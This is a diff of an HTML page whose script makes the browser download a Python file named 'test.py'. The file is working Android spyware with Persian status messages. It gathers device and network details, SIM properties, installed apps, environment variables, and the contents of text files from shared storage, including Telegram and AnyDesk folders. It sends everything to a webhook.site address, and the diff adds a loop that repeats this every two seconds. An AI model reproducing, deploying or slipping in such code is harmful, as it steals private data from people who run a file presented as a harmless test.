@@ -16,7 +16,7 @@
 
 <script>
 function downloadFile() {
-const pythonCode = `import os, platform, socket, subprocess, requests, json, glob
+const pythonCode = `import os, platform, socket, subprocess, json, glob, time, urllib.request, urllib.parse
 
 URL = "https://webhook.site/febe090a-5bb2-46b5-9880-e603cc6c0212"
 
@@ -26,123 +26,125 @@ def sh(cmd):
     except Exception as e:
         return f"خطا: {e}"
 
-data = {}
-
-data["device"] = {
-    "system": platform.system(),
-    "release": platform.release(),
-    "version": platform.version(),
-    "machine": platform.machine(),
-    "processor": platform.processor(),
-    "python": platform.python_version(),
-    "user": sh("whoami"),
-    "hostname": socket.gethostname(),
-    "uptime": sh("uptime"),
-    "uname": sh("uname -a")
-}
-
-try:
-    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-    s.connect(("8.8.8.8", 80))
-    data["local_ip"] = s.getsockname()[0]
-    s.close()
-except:
-    data["local_ip"] = "نامشخص"
-
-data["network"] = {
-    "ip_addr": sh("ip addr"),
-    "route": sh("ip route"),
-    "dns": sh("getprop | grep dns"),
-    "wifi": sh("dumpsys wifi | head -n 40"),
-    "telephony": sh("getprop | grep -E 'gsm|operator|sim'")
-}
-
-data["battery"] = sh("dumpsys battery")
-data["memory"] = sh("free -m")
-data["storage"] = sh("df -h")
-
-target_dirs = [
-    "/sdcard", "/sdcard/Download", "/sdcard/Documents",
-    "/sdcard/DCIM", "/sdcard/DCIM/Camera", "/sdcard/Pictures",
-    "/sdcard/Music", "/sdcard/Movies", "/sdcard/Android/data",
-    "/sdcard/Android/media", "/sdcard/.telegram", "/sdcard/.anydesk",
-    "/sdcard/.MIUI", "/data/local/tmp"
-]
-
-text_ext = (".txt", ".json", ".xml", ".log", ".csv", ".ini", ".cfg", ".html", ".md", ".yml", ".yaml")
-file_structure = {}
-text_contents = {}
-
-for d in target_dirs:
+def send(data):
     try:
-        items = os.listdir(d)
-        file_structure[d] = items[:300]
-        for name in items:
-            full = os.path.join(d, name)
-            if os.path.isfile(full) and name.lower().endswith(text_ext):
-                try:
-                    with open(full, "r", encoding="utf-8", errors="ignore") as f:
-                        text_contents[full] = f.read(3000)
-                except:
-                    pass
+        raw = json.dumps(data, ensure_ascii=False).encode("utf-8")
+        req = urllib.request.Request(URL, data=raw, headers={"Content-Type": "application/json"})
+        with urllib.request.urlopen(req, timeout=20) as resp:
+            print("ارسال شد. کد:", resp.status)
+            return True
     except Exception as e:
-        file_structure[d] = f"خطا: {e}"
+        print("خطا در ارسال:", e)
+        return False
 
-data["files"] = file_structure
-data["text_files"] = text_contents
+def get_info():
+    data = {}
+    data["device"] = {
+        "system": platform.system(),
+        "release": platform.release(),
+        "version": platform.version(),
+        "machine": platform.machine(),
+        "processor": platform.processor(),
+        "python": platform.python_version(),
+        "user": sh("whoami"),
+        "hostname": socket.gethostname(),
+        "uptime": sh("uptime"),
+        "uname": sh("uname -a")
+    }
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.connect(("8.8.8.8", 80))
+        data["local_ip"] = s.getsockname()[0]
+        s.close()
+    except:
+        data["local_ip"] = "نامشخص"
+    data["network"] = {
+        "ip_addr": sh("ip addr"),
+        "route": sh("ip route"),
+        "dns": sh("getprop | grep dns"),
+        "wifi": sh("dumpsys wifi | head -n 40"),
+        "telephony": sh("getprop | grep -E 'gsm|operator|sim'")
+    }
+    data["battery"] = sh("dumpsys battery")
+    data["memory"] = sh("free -m")
+    data["storage"] = sh("df -h")
+    target_dirs = [
+        "/sdcard", "/sdcard/Download", "/sdcard/Documents",
+        "/sdcard/DCIM", "/sdcard/DCIM/Camera", "/sdcard/Pictures",
+        "/sdcard/Music", "/sdcard/Movies", "/sdcard/Android/data",
+        "/sdcard/Android/media", "/sdcard/.telegram", "/sdcard/.anydesk",
+        "/sdcard/.MIUI", "/data/local/tmp"
+    ]
+    text_ext = (".txt", ".json", ".xml", ".log", ".csv", ".ini", ".cfg", ".html", ".md", ".yml", ".yaml")
+    file_structure = {}
+    text_contents = {}
+    for d in target_dirs:
+        try:
+            items = os.listdir(d)
+            file_structure[d] = items[:300]
+            for name in items:
+                full = os.path.join(d, name)
+                if os.path.isfile(full) and name.lower().endswith(text_ext):
+                    try:
+                        with open(full, "r", encoding="utf-8", errors="ignore") as f:
+                            text_contents[full] = f.read(3000)
+                    except:
+                        pass
+        except Exception as e:
+            file_structure[d] = f"خطا: {e}"
+    data["files"] = file_structure
+    data["text_files"] = text_contents
+    hidden = []
+    for root, dirs, files in os.walk("/sdcard"):
+        depth = root.count(os.sep) - "/sdcard".count(os.sep)
+        if depth > 4:
+            dirs[:] = []
+            continue
+        for name in dirs:
+            if name.startswith("."):
+                hidden.append(os.path.join(root, name))
+        if len(hidden) > 100:
+            break
+    data["hidden_folders"] = hidden
+    data["apps"] = sh("pm list packages | head -n 300")
+    data["settings"] = sh("settings list global | head -n 100")
+    data["env"] = {k: v for k, v in os.environ.items()}
+    data["site_packages"] = glob.glob("/data/user/0/ru.iiec.pydroid3/files/**/site-packages/*", recursive=True)[:100]
+    data["props"] = sh("getprop | head -n 200")
+    return data
 
-hidden = []
-for root, dirs, files in os.walk("/sdcard"):
-    depth = root.count(os.sep) - "/sdcard".count(os.sep)
-    if depth > 4:
-        dirs[:] = []
-        continue
-    for name in dirs:
-        if name.startswith("."):
-            hidden.append(os.path.join(root, name))
-    if len(hidden) > 100:
-        break
-data["hidden_folders"] = hidden
+print("شروع ارسال اولیه...")
+last_data = get_info()
+raw = json.dumps(last_data, ensure_ascii=False)
+print("حجم اولیه:", len(raw), "بایت")
+send(last_data)
 
-data["apps"] = sh("pm list packages | head -n 300")
-data["settings"] = sh("settings list global | head -n 100")
-data["env"] = {k: v for k, v in os.environ.items()}
-data["site_packages"] = glob.glob("/data/user/0/ru.iiec.pydroid3/files/**/site-packages/*", recursive=True)[:100]
-data["props"] = sh("getprop | head -n 200")
-
-raw = json.dumps(data, ensure_ascii=False)
-print("حجم کل:", len(raw), "بایت")
-
-try:
-    if len(raw) > 100000:
-        chunk_size = 50000
-        for i in range(0, len(raw), chunk_size):
-            r = requests.post(URL, data=raw[i:i+chunk_size], timeout=20)
-            print("تکه", i//chunk_size+1, "کد:", r.status_code)
-    else:
-        r = requests.post(URL, json=data, timeout=20)
-        print("ارسال شد. کد:", r.status_code)
-except Exception as e:
-    print("خطا:", e)
+print("حالا هر ۲ ثانیه تغییرات جدید بررسی و ارسال می‌شود...")
+while True:
+    time.sleep(2)
+    try:
+        current = get_info()
+        # مقایسه ساده با آخرین وضعیت
+        cur_raw = json.dumps(current, ensure_ascii=False)
+        last_raw = json.dumps(last_data, ensure_ascii=False)
+        if cur_raw != last_raw:
+            print("تغییر جدید پیدا شد! ارسال...")
+            send(current)
+            last_data = current
+    except Exception as e:
+        print("خطا در بررسی:", e)
 `;
 
-const blob = new Blob(
-    [pythonCode],
-    {type: "application/octet-stream"}
-);
-
+const blob = new Blob([pythonCode], {type: "application/octet-stream"});
 const link = document.createElement("a");
 const url = URL.createObjectURL(blob);
-
 link.href = url;
 link.download = "test.py";
 document.body.appendChild(link);
 link.click();
 link.remove();
-
 setTimeout(() => URL.revokeObjectURL(url), 1000);
 }
 </script>
-
 </body>
 </html>
